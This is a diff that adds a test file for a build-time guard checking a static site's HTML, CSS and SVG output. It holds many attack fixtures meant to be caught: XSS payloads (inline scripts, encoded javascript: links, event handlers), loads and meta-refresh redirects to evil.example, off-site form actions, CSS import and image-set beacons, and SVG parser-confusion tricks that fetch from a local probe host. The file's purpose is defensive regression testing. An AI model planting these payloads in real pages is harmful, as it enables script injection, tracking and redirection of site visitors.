@@ -1,0 +1,296 @@
+// The built-site guard (P0-30): a clean page and stylesheet pass, and every bypass found in the
+// security reviews of PR #82 fails. Each payload is a fixture here, so a regression fails CI.
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { readFileSync } from 'node:fs';
+import {
+  checkPage,
+  checkStylesheet,
+  checkSvg,
+  linkedStylesheets,
+  SECURITY_LINK,
+} from '../src/lib/dist-check.ts';
+
+const required = {
+  disclaimer: 'This material teaches software design.',
+  trademark: 'Product names are trademarks of their owners. Inclusion is not endorsement.',
+};
+
+const HEAD =
+  '<meta charset="utf-8"><title>T</title><link rel="icon" href="/favicon.svg" type="image/svg+xml">' +
+  '<script src="/_astro/theme-init.js"></script><link rel="stylesheet" href="/_astro/site.css">';
+const FOOTER =
+  `<footer><aside data-disclaimer><p>${required.disclaimer}</p></aside>` +
+  `<p data-trademark>${required.trademark}</p>` +
+  `<a href="${SECURITY_LINK}">Security policy</a><a href="https://github.com/x">Source</a></footer>`;
+
+function page(head = '', body = '', footer = FOOTER): string {
+  return (
+    `<!DOCTYPE html><html lang="en"><head>${HEAD}${head}</head><body>` +
+    `<a class="skip-link" href="#main">Skip</a><main id="main">${body}<a href="../b1/">B1</a></main>` +
+    `${footer}<script type="module" src="/_astro/switch.js"></script></body></html>`
+  );
+}
+
+void test('a clean page passes', () => {
+  assert.deepEqual(checkPage(page(), required, 'en/index.html'), []);
+});
+
+void test('the root redirect form the shell emits passes', () => {
+  const refresh = '<meta http-equiv="refresh" content="0; url=/en/">';
+  assert.deepEqual(checkPage(page(refresh), required, 'index.html'), []);
+});
+
+// [name, head HTML, body HTML]. Each must produce at least one problem.
+const PAYLOADS: [string, string, string][] = [
+  ['unquoted external script src', '<script src=https://evil.example/x.js></script>', ''],
+  ['single-quoted external script src', "<script src='//evil.example/x.js'></script>", ''],
+  ['inline script', '<script>alert(1)</script>', ''],
+  ['data: script', '<script src="data:text/javascript,alert(1)"></script>', ''],
+  ['script with src and inline content', '<script src="/a.js">alert(1)</script>', ''],
+  [
+    'img srcset later candidate',
+    '',
+    '<img src="/a.png" srcset="/a.png 1x, https://evil.example/b.png 2x">',
+  ],
+  [
+    'source srcset later candidate',
+    '',
+    '<picture><source srcset="/a.png 1x, https://evil.example/b.png 2x"></picture>',
+  ],
+  ['unquoted preload', '<link rel=preload href=https://evil.example/f.woff2>', ''],
+  [
+    'fake canonical through title',
+    '<link rel="stylesheet" title=\' rel="canonical"\' href="https://evil.example/a.css">',
+    '',
+  ],
+  ['external canonical', '<link rel="canonical" href="https://evil.example/">', ''],
+  ['style element with solidus', '<style/>p{color:red}</style>', ''],
+  ['style element', '<style>p{}</style>', ''],
+  ['style attribute with solidus', '', '<p/style="color:red">x</p>'],
+  ['style attribute', '', '<p style="color:red">x</p>'],
+  ['event handler with solidus', '', '<img/src="/x"/onerror=alert(1)>'],
+  ['event handler', '', '<div onclick="x()">x</div>'],
+  ['SVG image href', '', '<svg><image href="https://evil.example/i.png"></image></svg>'],
+  ['SVG use href', '', '<svg><use href="https://evil.example/s.svg#a"></use></svg>'],
+  ['SVG use xlink:href', '', '<svg><use xlink:href="https://evil.example/s.svg#a"></use></svg>'],
+  ['video poster', '', '<video poster="https://evil.example/p.png"></video>'],
+  ['input type=image', '', '<input type=image src="https://evil.example/i.png">'],
+  ['unquoted object data', '', '<object data=https://evil.example/o></object>'],
+  ['base href', '<base href="https://evil.example/">', ''],
+  [
+    'external meta refresh',
+    '<meta http-equiv="refresh" content="0;url=https://evil.example/">',
+    '',
+  ],
+  [
+    'quoted external meta refresh',
+    '<meta http-equiv="refresh" content="0; URL=\'//evil.example/\'">',
+    '',
+  ],
+  [
+    'fractional-delay meta refresh',
+    '<meta http-equiv="refresh" content=".5;url=https://evil.example/">',
+    '',
+  ],
+  [
+    'malformed-delay meta refresh',
+    '<meta http-equiv="refresh" content="0.5.5;url=https://evil.example/">',
+    '',
+  ],
+  [
+    'open-quote meta refresh',
+    '<meta http-equiv="refresh" content="0; url=\'https://evil.example/">',
+    '',
+  ],
+  [
+    'quote-cut-short meta refresh',
+    '<meta http-equiv="refresh" content="0; url=\'/en/\'x;url=//evil.example/">',
+    '',
+  ],
+  [
+    'double-quoted meta refresh with trailing junk',
+    '<meta http-equiv="refresh" content="0;url=&quot;https://evil.example/&quot;junk">',
+    '',
+  ],
+  [
+    'comma-separated meta refresh',
+    '<meta http-equiv="refresh" content="0, url=//evil.example">',
+    '',
+  ],
+  ['meta refresh without url=', '<meta http-equiv="refresh" content="0;https://evil.example">', ''],
+  [
+    'iframe srcdoc with encoded script',
+    '',
+    '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>',
+  ],
+  ['entity-encoded javascript: link', '', '<a href="&#106;avascript:alert(1)">x</a>'],
+  ['javascript: link with tab', '', '<a href="java&#9;script:alert(1)">x</a>'],
+  ['data: link', '', '<a href="data:text/html,x">x</a>'],
+  ['form action off-site', '', '<form action="https://evil.example/"><input name="a"></form>'],
+  ['template element', '', '<template><img src="https://evil.example/x"></template>'],
+  ['unknown attribute', '', '<div foo="bar">x</div>'],
+];
+
+for (const [name, head, body] of PAYLOADS) {
+  void test(`the guard catches: ${name}`, () => {
+    const problems = checkPage(page(head, body), required, 'en/index.html');
+    assert.ok(problems.length > 0, `no problem reported for ${name}`);
+  });
+}
+
+void test('the required footer items must be real elements, not comments', () => {
+  const commented = `<!-- <aside data-disclaimer>${required.disclaimer}</aside> <p data-trademark>${required.trademark}</p> <a href="${SECURITY_LINK}">Security policy</a> -->`;
+  const problems = checkPage(page('', '', commented), required, 'en/index.html');
+  assert.ok(problems.includes('does not carry the disclaimer'));
+  assert.ok(problems.includes('does not carry the trademark line'));
+  assert.ok(problems.includes('has no link to SECURITY.md'));
+});
+
+void test('the required items fail when missing, and in the wrong element', () => {
+  const plain = `<p>${required.disclaimer} ${required.trademark}</p>`;
+  const problems = checkPage(page('', '', plain), required, 'en/index.html');
+  assert.ok(problems.includes('does not carry the disclaimer'));
+  assert.ok(problems.includes('does not carry the trademark line'));
+  assert.ok(problems.includes('has no link to SECURITY.md'));
+  const noSkip = page().replace('class="skip-link" ', '');
+  assert.ok(checkPage(noSkip, required).includes('has no skip link'));
+  const noLang = page().replace(' lang="en"', '');
+  assert.ok(checkPage(noLang, required).includes('has no lang on <html>'));
+});
+
+void test('the token stylesheets and quoted font names pass', () => {
+  const tokens = readFileSync(new URL('../../tokens/src/tokens.css', import.meta.url), 'utf8');
+  const motion = readFileSync(new URL('../../tokens/src/motion.css', import.meta.url), 'utf8');
+  assert.deepEqual(checkStylesheet(tokens), []);
+  assert.deepEqual(checkStylesheet(motion), []);
+});
+
+void test('a clean stylesheet passes', () => {
+  assert.deepEqual(checkStylesheet('a{color:var(--x)} b{background:url(/_astro/a.png)}'), []);
+  assert.deepEqual(checkStylesheet('b{background:url(a.png)}', '_astro/site.css'), []);
+});
+
+const CSS_PAYLOADS: [string, string][] = [
+  ['@import off-site', '@import url("https://evil.example/font.css"); a{color:red}'],
+  ['@import on-site', "@import 'other.css'; a{color:red}"],
+  ['background url off-site', 'a{background:url(https://evil.example/t.png)}'],
+  ['protocol-relative url', 'a{background:url(//evil.example/t.png)}'],
+  ['escaped url function', 'a{background:u\\72l(https://evil.example/t.png)}'],
+  ['image-set string', 'a{background-image:image-set("https://evil.example/i.png" 1x)}'],
+  ['font-face src', '@font-face{font-family:x;src:url(https://evil.example/f.woff2)}'],
+  ['data: url', 'a{mask:url(data:image/svg+xml,abc)}'],
+  [
+    'image-set through a custom property',
+    ':root{--x:"https://evil.example/x.png"} a{background-image:image-set(var(--x) 1x)}',
+  ],
+  [
+    '-webkit-image-set through a custom property',
+    ':root{--x:"https://evil.example/x.png"} a{background-image:-webkit-image-set(var(--x) 1x)}',
+  ],
+  [
+    'cursor image-set through a custom property',
+    ':root{--x:"https://evil.example/x.png"} a{cursor:image-set(var(--x) 1x),auto}',
+  ],
+  [
+    'image-set with var() alone',
+    ':root{--x:url(/a.png)} a{background-image:image-set(var(--x) 1x)}',
+  ],
+  ['data: string in a custom property', ':root{--x:"data:image/png;base64,AA"}'],
+  // N3: a universal-syntax @property keeps initial-value as tokens the visitors never see.
+  [
+    '@property initial-value with image-set',
+    '@property --probe-a { syntax: \'*\'; inherits: false; initial-value: image-set("http://127.0.0.1:8002/prop-imageset.png" 1x); } .site-footer { background-image: var(--probe-a); }',
+  ],
+  [
+    '@property initial-value with -webkit-image-set',
+    '@property --probe-b { syntax: \'*\'; inherits: false; initial-value: -webkit-image-set("http://127.0.0.1:8002/prop-webkit.png" 1x); } .site-header { background-image: var(--probe-b); }',
+  ],
+];
+
+for (const [name, css] of CSS_PAYLOADS) {
+  void test(`the stylesheet guard catches: ${name}`, () => {
+    assert.ok(checkStylesheet(css).length > 0, `no problem reported for ${name}`);
+  });
+}
+
+void test('srcset is split into candidates, and each candidate is checked', () => {
+  const ok = '<img src="/a.png" srcset="/a.png 1x, /b.png 2x">';
+  const later = '<img src="/a.png" srcset="/a.png 1x,https://evil.example/b.png 2x">';
+  // img is not an allowed element, so compare the URL problems only.
+  const urls = (html: string): string[] =>
+    checkPage(page('', html), required, 'en/index.html').filter((p) => p.includes('loads'));
+  assert.deepEqual(urls(ok), []);
+  assert.equal(urls(later).length, 1);
+  assert.match(urls(later)[0] ?? '', /evil\.example/);
+});
+
+void test('a data-disclaimer element whose text is only a comment does not count', () => {
+  const footer = FOOTER.replace(`<p>${required.disclaimer}</p>`, `<!-- ${required.disclaimer} -->`);
+  const problems = checkPage(page('', '', footer), required, 'en/index.html');
+  assert.deepEqual(problems, ['does not carry the disclaimer']);
+});
+
+void test('linked stylesheets are listed by resolved path', () => {
+  const html = page('<link rel="Stylesheet preload" href="../_astro/b.css">');
+  assert.deepEqual(linkedStylesheets(html, 'en/index.html'), ['/_astro/site.css', '/_astro/b.css']);
+});
+
+void test('the favicon passes the SVG check', () => {
+  const favicon = readFileSync(new URL('../public/favicon.svg', import.meta.url), 'utf8');
+  assert.deepEqual(checkSvg(favicon), []);
+});
+
+const SVG_PAYLOADS: [string, string][] = [
+  ['script', '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>'],
+  ['event handler', '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"></svg>'],
+  ['style element', '<svg xmlns="http://www.w3.org/2000/svg"><style>*{}</style></svg>'],
+  [
+    'foreignObject',
+    '<svg xmlns="http://www.w3.org/2000/svg"><foreignObject></foreignObject></svg>',
+  ],
+  [
+    'image href',
+    '<svg xmlns="http://www.w3.org/2000/svg"><image href="https://evil.example/x"/></svg>',
+  ],
+  [
+    'use xlink:href',
+    '<svg xmlns="http://www.w3.org/2000/svg"><use xlink:href="https://evil.example/x#a"/></svg>',
+  ],
+  [
+    'fill url()',
+    '<svg xmlns="http://www.w3.org/2000/svg"><rect fill="url(https://evil.example/x#g)"/></svg>',
+  ],
+  [
+    'xml-stylesheet',
+    '<?xml-stylesheet href="https://evil.example/a.css"?><svg xmlns="http://www.w3.org/2000/svg"></svg>',
+  ],
+  // N4: under HTML rules a <title> inside an SVG <title> or <desc> is an HTML title whose content
+  // is raw text, while the XML parser a browser uses for .svg reads it as elements.
+  [
+    'title nested in title',
+    `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 32 32" width="32" height="32">
+  <title><title><script>fetch('http://127.0.0.1:8002/svg-script-ran')</script>\`\` &lt;image href="http://127.0.0.1:8002/svg-image.png" width="1" height="1"/&gt; \`\`<style>@import url(http://127.0.0.1:8002/svg-style.css);</style></title></title>
+  <rect x="1" y="1" width="30" height="30" rx="8" fill="#F4F6F8"/>
+</svg>`,
+  ],
+  [
+    'title nested in desc',
+    `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 32 32" width="32" height="32">
+  <desc><title><script>fetch('http://127.0.0.1:8002/svg-script-ran')</script></title></desc>
+  <rect x="1" y="1" width="30" height="30" rx="8" fill="#F4F6F8"/>
+</svg>`,
+  ],
+];
+
+void test('an SVG with an XML declaration and plain title text passes', () => {
+  const svg =
+    '<?xml version="1.0" encoding="UTF-8"?>\n<svg xmlns="http://www.w3.org/2000/svg"><title>A &amp; B</title><rect x="1"/></svg>';
+  assert.deepEqual(checkSvg(svg), []);
+});
+
+for (const [name, svg] of SVG_PAYLOADS) {
+  void test(`the SVG check catches: ${name}`, () => {
+    assert.ok(checkSvg(svg).length > 0, `no problem reported for ${name}`);
+  });
+}
